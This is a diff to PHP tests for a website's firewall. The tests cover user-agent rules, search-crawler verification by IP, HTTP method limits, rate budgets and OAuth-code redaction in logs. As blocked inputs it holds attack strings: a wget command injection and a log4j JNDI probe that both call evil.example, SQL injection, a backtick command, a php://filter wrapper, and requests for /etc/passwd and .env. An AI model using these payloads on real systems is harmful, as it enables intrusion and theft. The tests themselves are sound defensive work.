@@ -118,10 +118,34 @@ waf_check('api health from curl is allowed', waf_inspect([
     'headers' => ['accept' => '*/*', 'accept-language' => '', 'user-agent' => 'curl/8.7.1'],
 ])['action'] === 'allow');
 waf_check('OPTIONS preflight is allowed', waf_inspect(['method' => 'OPTIONS', 'path' => '/api/health'])['action'] === 'allow');
-waf_check('empty user agent alone does not block a page', waf_inspect([
+waf_check('empty user agent on a page is blocked', waf_blocked([
     'path' => '/',
     'headers' => ['user-agent' => '', 'accept' => 'text/html', 'accept-language' => 'en-US'],
+], 'empty_user_agent'));
+waf_check('empty user agent on the API is allowed', waf_inspect([
+    'path' => '/api/health',
+    'headers' => ['user-agent' => '', 'accept' => '*/*', 'accept-language' => ''],
 ])['action'] === 'allow');
+waf_check('empty user agent on an ownership proof is allowed', waf_inspect([
+    'path' => '/.well-known/atc24radar-verify.txt',
+    'headers' => ['user-agent' => '', 'accept' => '*/*', 'accept-language' => ''],
+])['action'] === 'allow');
+waf_check('curl on a page is blocked', waf_blocked([
+    'path' => '/download',
+    'headers' => ['user-agent' => 'curl/8.7.1', 'accept' => 'text/html', 'accept-language' => ''],
+], 'automation_client'));
+waf_check('the installer download link accepts a machine client', waf_inspect([
+    'path' => '/download/latest-version',
+    'headers' => ['user-agent' => 'curl/8.7.1', 'accept' => 'application/octet-stream', 'accept-language' => ''],
+])['action'] === 'allow');
+waf_check('the installer download link accepts an empty user agent', waf_inspect([
+    'path' => '/download/latest-version',
+    'headers' => ['user-agent' => '', 'accept' => 'application/octet-stream', 'accept-language' => ''],
+])['action'] === 'allow');
+waf_check('semrush is blocked', waf_blocked([
+    'path' => '/',
+    'headers' => ['user-agent' => 'Mozilla/5.0 (compatible; SemrushBot/7~bl; +http://www.semrush.com/bot.html)'],
+], 'unwanted_crawler'));
 
 // --- sensitive paths and files ------------------------------------------
 waf_check('wp-login is blocked', waf_blocked(['path' => '/wp-login.php'], 'sensitive_path'));
@@ -130,9 +154,12 @@ waf_check('dot path is blocked', waf_blocked(['path' => '/public/.git/config'], 
 waf_check('storage path is blocked', waf_blocked(['path' => '/storage/atc24radar.sqlite'], 'private_path'));
 waf_check('backup SQL file is blocked', waf_blocked(['path' => '/backup.sql'], 'sensitive_file'));
 waf_check('environment file is blocked', waf_blocked(['path' => '/.env'], 'dot_path'));
+waf_check('a temporary config backup is blocked', waf_blocked(['path' => '/config.php~'], 'sensitive_file'));
+waf_check('a direct etc/passwd request is blocked', waf_blocked(['path' => '/etc/passwd'], 'sensitive_path'));
 
 // --- injection signatures -----------------------------------------------
 waf_check('union select is blocked', waf_blocked(['path' => '/data', 'query' => 'q=1+UNION+SELECT+password+FROM+users'], 'sql_injection'));
+waf_check('a SQL line comment is blocked', waf_blocked(['path' => '/data', 'query' => 'id=1--'], 'sql_comment'));
 waf_check('boolean SQL injection is blocked', waf_blocked([
     'path' => '/data',
     'get' => ['q' => "1' OR '1'='1"],
@@ -143,6 +170,7 @@ waf_check('path traversal is blocked', waf_blocked(['path' => '/data', 'query' =
 waf_check('php filter wrapper is blocked', waf_blocked(['path' => '/data', 'query' => 'file=php://filter/convert.base64-encode/resource=index'], 'remote_code_execution'));
 waf_check('log4j probe is blocked', waf_blocked(['path' => '/data', 'query' => 'x=${jndi:ldap://evil.example/a}'], 'log4j_probe'));
 waf_check('command injection is blocked', waf_blocked(['path' => '/data', 'query' => 'host=x;wget+http://evil.example/a'], 'command_injection'));
+waf_check('a backtick command is blocked', waf_blocked(['path' => '/data', 'query' => 'x=%60id%60'], 'command_injection'));
 waf_check('null byte is blocked', waf_blocked(['path' => '/foo%00bar'], 'null_byte'));
 waf_check('CRLF in the path is blocked', waf_blocked(['path' => '/foo%0d%0aBar'], 'crlf_injection'));
 
@@ -151,6 +179,15 @@ $trace = waf_inspect(['method' => 'TRACE']);
 waf_check('TRACE is blocked with 405', $trace['action'] === 'block' && $trace['status'] === 405, json_encode($trace));
 $put = waf_inspect(['method' => 'PUT', 'path' => '/data']);
 waf_check('PUT is blocked with 405', $put['action'] === 'block' && $put['status'] === 405);
+$optionsPage = waf_inspect(['method' => 'OPTIONS', 'path' => '/login']);
+waf_check('OPTIONS outside the API is blocked with 405', $optionsPage['action'] === 'block' && $optionsPage['status'] === 405);
+waf_check('GET on a POST-only endpoint is 405', waf_inspect(['path' => '/api/emergency'])['status'] === 405);
+waf_check('HEAD on a POST-only endpoint is 405', waf_inspect(['method' => 'HEAD', 'path' => '/fpl-feed.php'])['status'] === 405);
+waf_check('POST on the emergency endpoint is allowed', waf_inspect(['method' => 'POST', 'path' => '/api/emergency'])['action'] === 'allow');
+waf_check('OPTIONS preflight on a POST-only API endpoint is allowed', waf_inspect(['method' => 'OPTIONS', 'path' => '/api/emergency'])['action'] === 'allow');
+waf_check('GET on the go-around endpoint is 405', waf_inspect(['path' => '/api/goarounds'])['status'] === 405);
+waf_check('POST on the go-around endpoint is allowed', waf_inspect(['method' => 'POST', 'path' => '/api/goarounds'])['action'] === 'allow');
+waf_check('chat keeps GET for reading messages', waf_inspect(['path' => '/api/chat'])['action'] === 'allow');
 waf_check('scanner user agent is blocked', waf_blocked([
     'headers' => ['user-agent' => 'sqlmap/1.8.7#stable (https://sqlmap.org)'],
 ], 'attack_tool'));
@@ -162,17 +199,39 @@ waf_check('scanner user agent is blocked', waf_blocked([
 // that broadens the rule to "contains bot" fails loudly instead of quietly
 // de-indexing the site.
 $searchAgents = [
-    'Googlebot' => 'Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)',
-    'Googlebot-Image' => 'Googlebot-Image/1.0',
-    'Google-InspectionTool' => 'Mozilla/5.0 (compatible; Google-InspectionTool/1.0;)',
-    'GoogleOther' => 'Mozilla/5.0 (compatible; GoogleOther)',
-    'Bingbot' => 'Mozilla/5.0 (compatible; bingbot/2.0; +http://www.bing.com/bingbot.htm)',
+    'Googlebot' => ['Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)', '66.249.66.1'],
+    'Googlebot-Image' => ['Googlebot-Image/1.0', '66.249.66.1'],
+    'Google-InspectionTool' => ['Mozilla/5.0 (compatible; Google-InspectionTool/1.0;)', '66.249.66.1'],
+    'Bingbot' => ['Mozilla/5.0 (compatible; bingbot/2.0; +http://www.bing.com/bingbot.htm)', '157.55.39.10'],
 ];
-foreach ($searchAgents as $label => $agent) {
-    waf_check($label . ' is allowed', waf_inspect([
-        'headers' => ['user-agent' => $agent, 'accept-language' => 'en-US,en;q=0.9'],
+foreach ($searchAgents as $label => $row) {
+    waf_check($label . ' from a published range is allowed', waf_inspect([
+        'ip' => $row[1],
+        'headers' => ['user-agent' => $row[0], 'accept-language' => 'en-US,en;q=0.9'],
     ])['action'] === 'allow');
 }
+waf_check('a non-search Google crawler is blocked', waf_blocked([
+    'ip' => '66.249.66.1',
+    'headers' => ['user-agent' => 'Mozilla/5.0 (compatible; GoogleOther)'],
+], 'unwanted_crawler'));
+waf_check('a fake Googlebot User-Agent is blocked', waf_blocked([
+    'ip' => '198.51.100.20',
+    'headers' => ['user-agent' => 'Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)'],
+], 'unverified_search_bot'));
+waf_check('a fake Bingbot User-Agent is blocked', waf_blocked([
+    'ip' => '198.51.100.20',
+    'headers' => ['user-agent' => 'Mozilla/5.0 (compatible; bingbot/2.0; +http://www.bing.com/bingbot.htm)'],
+], 'unverified_search_bot'));
+putenv('ATASOFT_WAF_BOT_VERIFIED_IPS=203.0.113.7');
+waf_check('an operator-verified test address passes as YandexBot', waf_inspect([
+    'ip' => '203.0.113.7',
+    'headers' => ['user-agent' => 'Mozilla/5.0 (compatible; YandexBot/3.0; +http://yandex.com/bots)'],
+])['action'] === 'allow');
+waf_check('a fake YandexBot User-Agent is blocked', waf_blocked([
+    'ip' => '198.51.100.20',
+    'headers' => ['user-agent' => 'Mozilla/5.0 (compatible; YandexBot/3.0; +http://yandex.com/bots)'],
+], 'unverified_search_bot'));
+putenv('ATASOFT_WAF_BOT_VERIFIED_IPS=');
 
 $aiAgents = [
     'GPTBot' => 'Mozilla/5.0 AppleWebKit/537.36 (KHTML, like Gecko); compatible; GPTBot/1.2; +https://openai.com/gptbot',
@@ -213,13 +272,29 @@ putenv('ATASOFT_WAF_AI_BOTS=');
 // blocked. The exemption must widen that one budget, not bypass the gate.
 $googlebot = 'Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)';
 $browser = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/141.0.0.0 Safari/537.36';
+$googleIp = '66.249.66.1';
 waf_check('Googlebot is recognised as a search crawler', atasoft_waf_is_search_bot($googlebot));
 waf_check('an ordinary browser is not a search crawler', !atasoft_waf_is_search_bot($browser));
-$crawlerLogin = atasoft_waf_limits_for(waf_req(['path' => '/login', 'headers' => ['user-agent' => $googlebot]]));
+$crawlerLogin = atasoft_waf_limits_for(waf_req(['ip' => $googleIp, 'path' => '/login', 'headers' => ['user-agent' => $googlebot]]));
 $browserLogin = atasoft_waf_limits_for(waf_req(['path' => '/login', 'headers' => ['user-agent' => $browser]]));
-waf_check('a search crawler gets a crawl-sized sign-in budget', (int) ($crawlerLogin['auth']['limit'] ?? 0) >= 600);
+waf_check('a verified search crawler gets a crawl-sized sign-in budget', (int) ($crawlerLogin['auth']['limit'] ?? 0) >= 600);
 waf_check('a browser keeps the tight sign-in budget', (int) ($browserLogin['auth']['limit'] ?? 0) === 30);
 waf_check('the flood ceiling still applies to a search crawler', isset($crawlerLogin['global']));
+$fakeCrawlerLimits = atasoft_waf_limits_for(waf_req(['path' => '/login', 'headers' => ['user-agent' => $googlebot]]));
+waf_check('a fake crawler UA gets only the human sign-in budget', (int) ($fakeCrawlerLimits['auth']['limit'] ?? 0) === 30);
+$pageLimits = atasoft_waf_limits_for(waf_req(['path' => '/', 'headers' => ['accept' => 'text/html']]));
+waf_check('an HTML navigation has a 120/min page budget', (int) ($pageLimits['pages']['limit'] ?? 0) === 120);
+waf_check('an API request has no page budget', !isset(atasoft_waf_limits_for(waf_req(['path' => '/data.php']))['pages']));
+$botPageLimits = atasoft_waf_limits_for(waf_req(['ip' => $googleIp, 'path' => '/', 'headers' => ['accept' => 'text/html', 'user-agent' => $googlebot]]));
+waf_check('a verified search crawler gets a high page budget', (int) ($botPageLimits['pages']['limit'] ?? 0) >= 3000);
+$pageAllowed = true;
+for ($i = 0; $i < 120; $i++) {
+    $pageAllowed = $pageAllowed && atasoft_waf_counter($pageLimits['pages']['key'], 120, 60)['allowed'];
+}
+waf_check('120 HTML navigations fit the page budget', $pageAllowed);
+waf_check('the 121st HTML navigation is refused', !atasoft_waf_counter($pageLimits['pages']['key'], 120, 60)['allowed']);
+$safeUrl = atasoft_waf_safe_url(['path' => '/login', 'query' => 'code=secret-value&next=%2F']);
+waf_check('log URL redacts the OAuth code', str_contains($safeUrl, 'code=[redacted]') && !str_contains($safeUrl, 'secret-value'), $safeUrl);
 
 waf_check('header override is blocked', waf_blocked([
     'headers' => ['x-original-url' => '/admin.php'],
